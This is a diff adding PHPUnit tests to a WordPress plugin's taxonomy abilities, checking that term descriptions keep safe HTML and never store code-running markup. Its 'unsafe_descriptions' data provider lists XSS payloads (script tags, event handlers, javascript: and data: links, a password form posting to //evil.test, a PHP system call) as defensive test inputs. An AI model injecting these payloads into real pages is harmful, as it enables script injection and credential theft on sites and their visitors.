@@ -482,6 +482,43 @@ class TaxonomiesAbilityTest extends TestCase {
 		$this->assertSame( $new_parent, $result['parent'] );
 	}
 
+	/**
+	 * An update that changes nothing is accepted as in 1.6.0 and says so; `taxonomy` only selects the term.
+	 *
+	 * @return void
+	 */
+	public function test_update_term_without_a_change_says_so(): void {
+		$ability = wp_get_ability( 'albert/update-term' );
+		if ( ! $ability ) {
+			$this->markTestSkipped( 'albert/update-term is not registered.' );
+		}
+
+		$term_id = self::factory()->term->create( [ 'taxonomy' => 'category' ] );
+
+		foreach ( [
+			[ 'id' => $term_id ],
+			[
+				'id'       => $term_id,
+				'taxonomy' => 'category',
+			],
+		] as $input ) {
+			$result = $ability->execute( $input );
+
+			$this->assertIsArray( $result, is_wp_error( $result ) ? $result->get_error_message() : '' );
+			$this->assertFalse( $result['changed'] );
+			$this->assertStringStartsWith( 'Nothing changed.', $result['message'] );
+		}
+
+		$result = $ability->execute(
+			[
+				'id'          => $term_id,
+				'taxonomy'    => 'category',
+				'description' => '',
+			]
+		);
+		$this->assertArrayNotHasKey( 'changed', $result, 'Clearing one field is a change.' );
+	}
+
 	// ─── DeleteTerm ─────────────────────────────────────────────────
 
 	/**
@@ -926,5 +963,358 @@ class TaxonomiesAbilityTest extends TestCase {
 
 		$this->assertWPError( $result );
 		$this->assertSame( 'taxonomy_not_rest_enabled', $result->get_error_code() );
+	}
+
+	// ─── HTML in descriptions ───────────────────────────────────────
+
+	/**
+	 * A description keeps its markup on create and update, without event handlers.
+	 *
+	 * @return void
+	 */
+	public function test_a_description_keeps_its_html(): void {
+		$html    = "<h2>Drums</h2>\n<p>It's a \\ <strong>kit</strong></p>\n<ul><li>Snare</li></ul>";
+		$created = ( new CreateTerm() )->execute(
+			[
+				'name'        => 'Drums',
+				'description' => $html,
+			]
+		);
+
+		$this->assertIsArray( $created );
+		$this->assertSame( $html, get_term( $created['id'] )->description );
+
+		$updated = ( new UpdateTerm() )->execute(
+			[
+				'id'          => $created['id'],
+				'description' => '<p onclick="alert(1)">New</p><img alt="Kit" src="x.jpg">',
+			]
+		);
+
+		// WordPress 7.1 writes the image with a closing slash.
+		$this->assertSame( '<p>New</p><img alt="Kit" src="x.jpg">', str_replace( ' />', '>', $updated['description'] ) );
+		$this->assertSame( $updated['description'], get_term( $created['id'] )->description );
+	}
+
+	/**
+	 * Changing only the name leaves the stored description exactly as it was.
+	 *
+	 * @return void
+	 */
+	public function test_renaming_leaves_the_description_alone(): void {
+		$html = '<div class="intro"><p>Stays</p><iframe src="https://example.test"></iframe></div>';
+		$id   = $this->term_with_description( $html );
+
+		$result = ( new UpdateTerm() )->execute(
+			[
+				'id'   => $id,
+				'name' => 'Renamed',
+			]
+		);
+
+		$this->assertSame( 'Renamed', $result['name'] );
+		$this->assertSame( $html, get_term( $id )->description );
+	}
+
+	/**
+	 * An empty description still clears it.
+	 *
+	 * @return void
+	 */
+	public function test_an_empty_description_clears_it(): void {
+		$id = $this->term_with_description( '<p>Old</p>' );
+
+		( new UpdateTerm() )->execute(
+			[
+				'id'          => $id,
+				'description' => '',
+			]
+		);
+
+		$this->assertSame( '', get_term( $id )->description );
+	}
+
+	/**
+	 * WordPress's own filter is back afterwards, also when the save fails.
+	 *
+	 * @return void
+	 */
+	public function test_saves_elsewhere_are_filtered_as_before(): void {
+		$input = [
+			'name'        => 'One',
+			'description' => '<p>One</p>',
+		];
+		$this->assertIsArray( ( new CreateTerm() )->execute( $input ) );
+		$this->assertWPError( ( new CreateTerm() )->execute( $input ), 'The name is taken.' );
+
+		$this->assertSame( 10, has_filter( 'pre_term_description', 'wp_filter_kses' ) );
+
+		$term = wp_insert_term( 'Two', 'category', [ 'description' => '<p>Two</p>' ] );
+		$this->assertSame( 'Two', get_term( $term['term_id'] )->description );
+	}
+
+	/**
+	 * The filter comes back at its own priority when a save breaks off halfway.
+	 *
+	 * @return void
+	 */
+	public function test_the_filter_is_back_after_an_exception(): void {
+		remove_filter( 'pre_term_description', 'wp_filter_kses' );
+		add_filter( 'pre_term_description', 'wp_filter_kses', 0 );
+		$fail = static function (): void {
+			throw new \RuntimeException( 'Broken plugin.' );
+		};
+		add_action( 'created_category', $fail );
+
+		try {
+			( new CreateTerm() )->execute(
+				[
+					'name'        => 'Broken',
+					'description' => '<p>Text</p>',
+				]
+			);
+			$this->fail( 'Expected the exception.' );
+		} catch ( \RuntimeException $e ) {
+			$this->assertSame( 0, has_filter( 'pre_term_description', 'wp_filter_kses' ) );
+		} finally {
+			remove_action( 'created_category', $fail );
+		}
+
+		$term = wp_insert_term( 'After', 'category', [ 'description' => '<p>After</p>' ] );
+		$this->assertSame( 'After', get_term( $term['term_id'] )->description );
+	}
+
+	/**
+	 * Whatever follows a description on the page stays outside it.
+	 *
+	 * Checked with an HTML parser: WordPress versions write the same safe HTML differently.
+	 *
+	 * @dataProvider open_tags
+	 *
+	 * @param string $html The description as sent.
+	 *
+	 * @return void
+	 */
+	public function test_open_tags_do_not_swallow_the_page( string $html ): void {
+		$result = ( new CreateTerm() )->execute(
+			[
+				'name'        => 'Open',
+				'description' => $html,
+			]
+		);
+		$saved  = get_term( $result['id'] )->description;
+
+		$page = \WP_HTML_Processor::create_fragment( '<section>' . $saved . '<b class="inside"></b></section><i class="after"></i>' );
+		$this->assertTrue( $page->next_tag( [ 'class_name' => 'inside' ] ), $saved );
+		$this->assertSame( [ 'HTML', 'BODY', 'SECTION', 'B' ], $page->get_breadcrumbs(), $saved );
+		$this->assertTrue( $page->next_tag( [ 'class_name' => 'after' ] ), $saved );
+		$this->assertSame( [ 'HTML', 'BODY', 'I' ], $page->get_breadcrumbs(), $saved );
+	}
+
+	/**
+	 * Markup that leaves a tag open, or that only looks closed.
+	 *
+	 * @return array<string, array{string}>
+	 */
+	public static function open_tags(): array {
+		return [
+			'open tags'             => [ '<div><p>Text</p><textarea>Rest' ],
+			'unfinished tag'        => [ '<p>Text</p><textarea' ],
+			'space before the name' => [ '<p>Text</p>< textarea>Rest' ],
+			'null byte in the name' => [ "<p>Text</p><textarea\0>Rest" ],
+			'odd custom element'    => [ '<p>Text</p><a-' . str_repeat( 'a', 40 ) . '!><textarea>Rest' ],
+			'closed in a comment'   => [ '<div><!-- </div> -->Text</div>' ],
+			'opened in a comment'   => [ '<!-- <div><div> --><p>Text</p>' ],
+			'extra closing tags'    => [ '</div></section><p>Text</p></div>' ],
+		];
+	}
+
+	/**
+	 * Closing tags leaves ordinary markup alone.
+	 *
+	 * @return void
+	 */
+	public function test_closing_tags_does_not_damage_markup(): void {
+		$markup = [
+			'<!-- wp:paragraph {"a":1} --><p>Text</p><!-- /wp:paragraph -->' => '<!-- wp:paragraph {"a":1} --><p>Text</p><!-- /wp:paragraph -->',
+			'<img src=photo.jpg>'                        => '<img src="photo.jpg">',
+			'<table><tbody><tr><td>1 &lt; 2</td></tr></tbody></table>' => '<table><tbody><tr><td>1 &lt; 2</td></tr></tbody></table>',
+			'<ul><li>One<ul><li>Two</li></ul></li></ul>' => '<ul><li>One<ul><li>Two</li></ul></li></ul>',
+		];
+
+		foreach ( $markup as $html => $expected ) {
+			$result = ( new CreateTerm() )->execute(
+				[
+					'name'        => uniqid( 'Markup ' ),
+					'description' => $html,
+				]
+			);
+			$this->assertSame( $expected, str_replace( ' />', '>', get_term( $result['id'] )->description ) );
+		}
+	}
+
+	/**
+	 * A term another plugin saves during Albert's save is filtered by WordPress as always.
+	 *
+	 * @return void
+	 */
+	public function test_a_term_saved_meanwhile_is_still_filtered(): void {
+		$id     = $this->term_with_description( '<p>Stored</p>' );
+		$nested = [];
+		$other  = static function () use ( &$nested, &$other ): void {
+			remove_action( 'created_category', $other );
+			remove_action( 'edited_category', $other );
+			$term     = wp_insert_term( 'Nested ' . count( $nested ), 'category', [ 'description' => '<p>Nested</p>' ] );
+			$nested[] = get_term( $term['term_id'] )->description;
+		};
+
+		add_action( 'created_category', $other );
+		( new CreateTerm() )->execute(
+			[
+				'name'        => 'Outer',
+				'description' => '<p>Outer</p>',
+			]
+		);
+		add_action( 'edited_category', $other );
+		( new UpdateTerm() )->execute(
+			[
+				'id'   => $id,
+				'name' => 'Renamed',
+			]
+		);
+
+		$this->assertSame( [ 'Nested', 'Nested' ], $nested );
+	}
+
+	/**
+	 * Nothing that runs code is saved, whoever asks and also where the site removed WordPress's filter.
+	 *
+	 * @dataProvider unsafe_descriptions
+	 *
+	 * @param string $html Unsafe markup.
+	 *
+	 * @return void
+	 */
+	public function test_unsafe_html_is_never_saved( string $html ): void {
+		$id = self::factory()->category->create();
+
+		foreach ( [ 'administrator', 'editor' ] as $role ) {
+			$user_id = self::factory()->user->create( [ 'role' => $role ] );
+			if ( $role === 'administrator' && is_multisite() ) {
+				grant_super_admin( $user_id );
+			}
+			wp_set_current_user( $user_id );
+			$this->assertTrue( $role === 'editor' || current_user_can( 'unfiltered_html' ) );
+
+			foreach ( [ true, false ] as $core_filter ) {
+				if ( ! $core_filter ) {
+					remove_filter( 'pre_term_description', 'wp_filter_kses' );
+				}
+
+				$created = ( new CreateTerm() )->execute(
+					[
+						'name'        => uniqid( 'Term ' ),
+						'description' => $html,
+					]
+				);
+				$updated = ( new UpdateTerm() )->execute(
+					[
+						'id'          => $id,
+						'description' => $html,
+					]
+				);
+
+				if ( ! $core_filter ) {
+					add_filter( 'pre_term_description', 'wp_filter_kses' );
+				}
+
+				foreach ( [ $created['id'], $updated['id'] ] as $term_id ) {
+					$this->assert_runs_nothing( get_term( $term_id )->description );
+				}
+			}
+		}
+	}
+
+	/**
+	 * Markup that would run code, load a frame or send a form.
+	 *
+	 * @return array<string, array{string}>
+	 */
+	public static function unsafe_descriptions(): array {
+		return [
+			'script'             => [ '<script>alert(1)</script>' ],
+			'script, odd case'   => [ '<ScRiPt src=//evil.test/x.js></sCrIpT>' ],
+			'nested script'      => [ '<scr<script>ipt>alert(1)</scr</script>ipt>' ],
+			'event attribute'    => [ '<img src=x onerror=alert(1)>' ],
+			'slash for a space'  => [ '<img/src="x"/onerror=alert(1)>' ],
+			'event, line breaks' => [ "<p\nonmouseover\n=\n'alert(1)'>x</p>" ],
+			'script address'     => [ '<a href="javascript:alert(1)">x</a>' ],
+			'encoded address'    => [ '<a href="java&#115;cript&colon;alert(1)">x</a>' ],
+			'address with a tab' => [ "<a href=\"java\tscript:alert(1)\">x</a>" ],
+			'data address'       => [ '<a href="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">x</a>' ],
+			'iframe'             => [ '<iframe srcdoc="<script>alert(1)</script>"></iframe>' ],
+			'svg'                => [ '<svg onload=alert(1)><script>alert(1)</script></svg>' ],
+			'object and embed'   => [ '<object data="javascript:alert(1)"></object><embed src="//evil.test/x.swf">' ],
+			'form'               => [ '<form action="//evil.test"><input name="password"></form>' ],
+			'base and meta'      => [ '<base href="//evil.test"><meta http-equiv="refresh" content="0;url=//evil.test">' ],
+			'style address'      => [ '<p style="background:url(javascript:alert(1))">x</p><style>@import "//evil.test";</style>' ],
+			'null byte'          => [ "<scr\0ipt>alert(1)</scr\0ipt><img src=x on\0error=alert(1)>" ],
+			'invalid utf-8'      => [ "\xC0<script>alert(1)</script>" ],
+			'comment'            => [ '<!--><script>alert(1)</script>-->' ],
+			'slashed quotes'     => [ '<a title="\\" onclick="alert(1)//">x</a>' ],
+			'php'                => [ '<?php system( "id" ); ?>' ],
+		];
+	}
+
+	/**
+	 * Parse a description as a browser would and check every tag and attribute.
+	 *
+	 * @param string $html The stored description.
+	 *
+	 * @return void
+	 */
+	private function assert_runs_nothing( string $html ): void {
+		$this->assertStringNotContainsString( '<?', $html );
+
+		$document = new \DOMDocument();
+		libxml_use_internal_errors( true );
+		$document->loadHTML( '<?xml encoding="utf-8"?><body>' . $html . '</body>' );
+		libxml_clear_errors();
+
+		// An <object> stays only without its source, unless that is a PDF in the media library.
+		$safe = [ 'html', 'body', 'p', 'a', 'img', 'object' ];
+		foreach ( $document->getElementsByTagName( '*' ) as $element ) {
+			// phpcs:ignore WordPress.NamingConventions.ValidVariableName.UsedPropertyNotSnakeCase -- PHP's own property.
+			$this->assertContains( $element->nodeName, $safe, $html );
+			foreach ( $element->attributes as $attribute ) {
+				$this->assertStringStartsNotWith( 'on', strtolower( $attribute->name ), $html );
+				$this->assertDoesNotMatchRegularExpression( '/(javascript|data|vbscript)\s*:/i', (string) preg_replace( '/[\x00-\x20]+/', '', $attribute->value ), $html );
+			}
+		}
+
+		$tags = new \WP_HTML_Tag_Processor( $html );
+		while ( $tags->next_tag() ) {
+			$this->assertContains( strtolower( (string) $tags->get_tag() ), $safe, $html );
+			$this->assertSame( [], $tags->get_attribute_names_with_prefix( 'on' ) ?? [], $html );
+			$this->assertNull( $tags->get_attribute( 'srcdoc' ), $html );
+			$this->assertTrue( $tags->get_tag() !== 'OBJECT' || $tags->get_attribute( 'data' ) === null, $html );
+		}
+	}
+
+	/**
+	 * A category whose description was stored without WordPress's filter.
+	 *
+	 * @param string $html The description.
+	 *
+	 * @return int Term ID.
+	 */
+	private function term_with_description( string $html ): int {
+		remove_filter( 'pre_term_description', 'wp_filter_kses' );
+		$id = self::factory()->category->create( [ 'description' => $html ] );
+		add_filter( 'pre_term_description', 'wp_filter_kses' );
+
+		$this->assertSame( $html, get_term( $id )->description );
+
+		return $id;
 	}
 }
